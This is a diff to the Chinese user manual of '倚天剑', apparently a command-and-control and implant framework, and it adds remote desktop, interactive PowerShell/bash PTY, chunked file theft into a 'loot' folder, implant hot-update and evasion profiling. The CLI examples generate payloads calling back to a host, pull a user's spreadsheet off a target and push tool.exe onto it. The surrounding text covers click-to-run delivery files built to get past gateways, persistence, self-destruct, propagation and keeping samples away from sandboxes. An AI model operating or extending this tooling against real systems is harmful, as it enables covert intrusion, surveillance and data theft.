@@ -1,6 +1,6 @@
 # 倚天剑 · 完整使用手册
 
-> 当前版本：1.4.7 · [返回 README](../README.md) · [架构与分层](architecture.md) · [API v2](api-v2.md)
+> 当前版本：1.4.8 · [返回 README](../README.md) · [架构与分层](architecture.md) · [API v2](api-v2.md)
 
 ## 目录
 
@@ -344,6 +344,14 @@ Linux 单文件 .py 对应的行为
 
 这些全自动，没有对应的手动命令。`selfdestruct` 时会再跑一遍 ④，然后才拆驻留、删自身。
 
+### 复用于热更新与下载
+
+- 高级策略里的「复用于热更新（同 build 身份）」下拉会列出 `/api/builds` 的历史构建。
+  选中后，新包沿用同一 `build_id` / `build_token`，才能被同会话的一键更新接受；
+  不选则生成全新身份，只适合首次上线。
+- 「生成后自动下载」默认关闭；下载不再删除服务器副本，产物保留在 `payloads/`
+  供一键更新或再次下载。即使勾选自动下载，服务器副本也仍然保留。
+
 ## 2.7 右侧 · 投递
 
 把载荷包成一个点开就执行的文件。19 种形态，按网关能拦什么来分组：
@@ -391,6 +399,58 @@ Linux 单文件 .py 对应的行为
 
 ---
 
+
+## 2.8 实时桌面
+
+仅支持 **TCP/relay 会话 + 带 `desktop` 能力的新版 C# 载荷**。切到「桌面」标签会自动开流，
+顶部可调帧率 / JPEG 质量 / 最大宽度；点击画面后可用鼠标、滚轮、键盘，输入框可发送中文文本。
+「停止」断开流；切换会话或离开标签会自动关闭。
+
+当前会话不支持时，「开始」按钮会被禁用并在悬停提示原因（HTTP/DNS 会话或旧载荷缺 `desktop`），
+不会等到 API 返回 409 才发现。
+
+## 2.9 PTY 终端
+
+仅支持 **TCP/relay 会话 + `pty` 能力**（新版 C# / Python 载荷）。
+
+1. 选 shell（`cmd` / `powershell` / `pwsh` / `bash`）→「打开 PTY」；
+2. 输入框回车发送，输出经 WebSocket 实时回传；
+3. 徽标显示流 ID 与目标主机；「关闭」、切换会话或离开标签都会关闭旧 PTY 并清屏。
+
+与主「终端」的区别：主终端是逐条命令的任务模式（beacon 也能用、断线可排队）；
+PTY 是真正的交互 shell，只支持长连接，会话切换时会强制关闭，避免把输入发到上一台机器。
+
+## 2.10 分块传输
+
+仅支持 **TCP/relay 会话 + `xfer` 能力**。两种方向：
+
+- **下载到 loot**：填目标路径（可选保存名、`gzip`/`raw` 编码）→ 分块读取、逐块 CRC32、
+  服务端整文件 SHA-256 校验后落入 `~/.yitian/loot/`；完成后可到「文件 → 本机回收区」下载到本机。
+- **从 loot 上传**：左侧来源是 loot 中的文件名（先把本机文件上传到文件页的「本机回收区」），
+  填目标路径、编码与限速 → 分块发送并等待远端 ACK，支持断点续传。
+
+进度条显示字节进度、wire/raw 大小与编码；失败原因写在状态行。`POST /api/xfer/cancel` 可取消。
+
+## 2.11 运维
+
+进入运维页顶部会显示「当前目标：user@host [会话ID]」。切换会话会关闭旧 PTY、
+清空配置/画像/更新状态并按需重载，不会把上一台机器的参数应用到新机器。
+
+- **载荷热更新**：只有一个「一键更新」按钮。自动选包顺序：
+  ① 与会话同 `build_id` 的构建产物（构建记录的 `meta.path`）→
+  ② 同名构建的最新包 → ③ 当前平台（`.exe`/`.py`/`.apk`）最新包。
+  前提是新包与目标会话同 `build_id`/`build_token`（在构建时选「复用于热更新」或使用 CLI `--reuse-build`）；
+  否则载荷验签失败，阶段显示 `校验失败 verify_failed`。阶段依次为：已下发 / 下载中 / 校验中 /
+  应用中 / 等待系统确认并重启 / 已完成。Android 需在手机上确认系统安装（华为可能还有纯净模式/滑块），
+  载荷无法静默跳过。
+- **运行时热配置**：先「读取当前配置」，确认目标会话后才可「应用热配置」；切换会话会清空旧值并要求重读。
+  载荷缺 `hotcfg` 能力时按钮禁用并提示原因。支持 sleep / jitter；更细的 rhythm / endpoints 走 CLI 或 API。
+- **环境画像与对抗建议**：风险徽标、评分（0–100）、平台、来源、置信度、tags、环境信号（findings）、
+  建议动作（recommendations）、`ops_plan` / `persistence` 与原始 JSON。环境来自载荷上报；
+  老载荷未上报时用会话元数据兜底并标为低置信度，建议重装新版载荷或下发 `profile` 补采。
+- 所有按钮都按当前会话的 `caps` 与传输方式检查：不支持的按钮灰掉，悬停显示缺少的能力或限制原因。
+
+---
 
 # 第三部分 · 命令参考
 
@@ -491,7 +551,7 @@ shell cmd="wmic product get name,version" timeout=120
 
 ### 能力扩展
 
-基础版（`lite`）只带上面这些核心命令，其余靠运行时注入：
+核心命令随载荷内置，其余能力靠运行时注入：
 
 | 命令 | 参数 | 说明 |
 |---|---|---|
@@ -549,6 +609,27 @@ python -m yitian.server.cli watch
 
 # 给会话注入能力包
 python -m yitian.server.cli extend <会话ID> net -w
+
+# 热更新（省略 payload 时自动选当前平台最新匹配包；新包需同 build 身份）
+python -m yitian.server.cli update <会话ID>
+
+# 构建时复用旧 build 身份（同 build_id/build_token，可被同会话热更新）
+python -m yitian.server.cli gen --host 1.2.3.4 --reuse-build <旧 build_id 或名称> --name yj_v2
+
+# 环境画像与对抗建议
+python -m yitian.server.cli profile <会话ID>
+
+# 运行时热配置：查看 / 修改 sleep 与 jitter
+python -m yitian.server.cli config <会话ID>
+python -m yitian.server.cli config <会话ID> --sleep 3 --jitter 10
+
+# 分块传输：下载到 loot / 从 loot 上传到目标
+python -m yitian.server.cli xfer get <会话ID> "C:\Users\a\报表.xlsx"
+python -m yitian.server.cli xfer put <会话ID> "C:\Windows\Temp\tool.exe" tool.exe
+
+# PTY 与实时桌面（REST 薄封装；桌面帧在控制台查看）
+python -m yitian.server.cli term open <会话ID> --shell powershell
+python -m yitian.server.cli desk open <会话ID> --fps 2 --quality 60 --width 1280
 ```
 
 ## 3.3 生成载荷（命令行方式）
@@ -703,7 +784,7 @@ python -m yitian.server.cli gen --host 10.0.0.5 --port 9101 --name yj_child
 做法：基础命令编进壳里，扩展能力做成包，上线后按需注入。
 
 ```powershell
-# 构建基础版（153 KB，94 条内置命令够用）
+# 常规 C# 构建（内置全部命令）
 python -m yitian.server.cli gen --host 1.2.3.4 --lang cs --name yj_slim
 
 # 上线后按需注入
@@ -1291,7 +1372,7 @@ yitian/
 │   ├── agent.py            植入体：4 种传输 + Executor + 主循环
 │   └── ops.py              自运维：持久化 / 隐藏迁移 / 自毁 / 传播
 spec/                       协议单一事实来源 protocol.json + 黄金向量 test_vectors.json
-tests/                      33 个测试套件
+tests/                      48 个测试套件
 tools/                      运维与调试脚本
 tools/codegen/              gen_protocol.py：读 spec 生成三端协议常量（--check 给 CI）
 tools/lock_deps.py          依赖锁文件生成（requirements*.lock，--check 校验）
@@ -1466,7 +1547,7 @@ CI 门禁（1.0.5）：Ubuntu 3.10 / 3.12（`standard`，3.12 带覆盖率门禁
 - 内存扫描（有反 dump，但不是全内存加密）
 - 云端信誉（新样本首次出现必然无信誉记录）
 
-投放顺序：先投一个 `--lite` 的测试样本，确认能上线再投正式样本。
+投放顺序：先在测试机投一个样本，确认能上线再投正式样本。
 正式样本不要拿去撞沙箱。
 
 ## 8.4 已修缺陷清单
@@ -1577,7 +1658,7 @@ Get-ChildItem tests\test_*.py | ForEach-Object {
 }
 ```
 
-35 个套件：
+全量 48 个套件由 `tests/helpers/runall.py` 统一运行，下面列主要套件：
 
 | 套件 | 覆盖 |
 |---|---|
